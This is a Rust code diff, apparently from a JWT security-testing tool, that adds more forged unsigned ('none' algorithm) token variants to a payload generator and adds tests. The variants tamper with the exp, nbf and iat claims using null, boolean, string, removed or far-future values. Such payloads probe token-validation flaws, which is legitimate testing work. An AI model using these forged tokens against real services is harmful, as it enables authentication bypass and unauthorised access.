@@ -1431,6 +1431,16 @@ pub fn generate_claims_exp_payload(token: &str) -> Result<Vec<String>> {
     }
     {
         let mut c = base.clone();
+        c.insert("exp".into(), serde_json::Value::Null);
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
+        c.insert("exp".into(), json!(true));
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
         c.remove("nbf");
         payloads.push(none_token_from_claims(&c)?);
     }
@@ -1440,10 +1450,30 @@ pub fn generate_claims_exp_payload(token: &str) -> Result<Vec<String>> {
         c.insert("nbf".into(), json!(0));
         payloads.push(none_token_from_claims(&c)?);
     }
+    {
+        let mut c = base.clone();
+        c.insert("nbf".into(), json!(far_future));
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
+        c.insert("nbf".into(), json!("0"));
+        payloads.push(none_token_from_claims(&c)?);
+    }
     // iat far in the future.
     {
         let mut c = base.clone();
         c.insert("iat".into(), json!(far_future));
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
+        c.insert("iat".into(), json!(far_future.to_string()));
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
+        c.remove("iat");
         payloads.push(none_token_from_claims(&c)?);
     }
 
@@ -3191,6 +3221,10 @@ mod tests {
         let payloads = generate_claims_exp_payload(DUMMY_TOKEN).expect("exp ok");
         let mut saw_far_int = false;
         let mut saw_string = false;
+        let mut saw_invalid_exp = false;
+        let mut saw_nbf_future = false;
+        let mut saw_iat_string = false;
+        let mut saw_iat_removed = false;
         for p in &payloads {
             let v = decode_claims(p);
             if let Some(exp) = v.get("exp") {
@@ -3200,10 +3234,26 @@ mod tests {
                 if exp.is_string() {
                     saw_string = true;
                 }
+                if exp.is_null() || exp.is_boolean() {
+                    saw_invalid_exp = true;
+                }
+            }
+            if v.get("nbf").and_then(Value::as_i64) == Some(253402300799) {
+                saw_nbf_future = true;
+            }
+            if v.get("iat").is_some_and(Value::is_string) {
+                saw_iat_string = true;
+            }
+            if !v.as_object().unwrap().contains_key("iat") {
+                saw_iat_removed = true;
             }
         }
         assert!(saw_far_int, "expected far-future int exp");
         assert!(saw_string, "expected numeric-string exp (type juggling)");
+        assert!(saw_invalid_exp, "expected null/boolean exp type probes");
+        assert!(saw_nbf_future, "expected far-future nbf probe");
+        assert!(saw_iat_string, "expected numeric-string iat probe");
+        assert!(saw_iat_removed, "expected removed iat probe");
     }
 
     #[test]
